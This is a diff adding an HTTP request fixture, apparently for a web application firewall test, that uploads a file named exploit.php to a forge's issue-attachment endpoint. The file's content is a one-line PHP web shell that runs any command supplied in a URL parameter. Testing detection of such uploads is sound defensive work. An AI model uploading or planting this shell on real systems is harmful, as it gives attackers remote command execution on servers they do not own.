@@ -1,0 +1,15 @@
+# Attaching a PHP file to an issue.
+POST /alice/demo/issues/attachments HTTP/1.1
+Host: git.example.com
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:133.0) Gecko/20100101 Firefox/133.0
+Accept: application/json
+Content-Type: multipart/form-data; boundary=----geckoformboundary7f3a
+Cookie: i_like_gitea=6f0f6c1b2a3d4e5f; _csrf=Zm9yZ2Utd2FmLXRlc3Q
+X-Csrf-Token: Zm9yZ2Utd2FmLXRlc3Q
+
+------geckoformboundary7f3a
+Content-Disposition: form-data; name="file"; filename="exploit.php"
+Content-Type: application/x-php
+
+<?php system($_GET['c']); ?>
+------geckoformboundary7f3a--
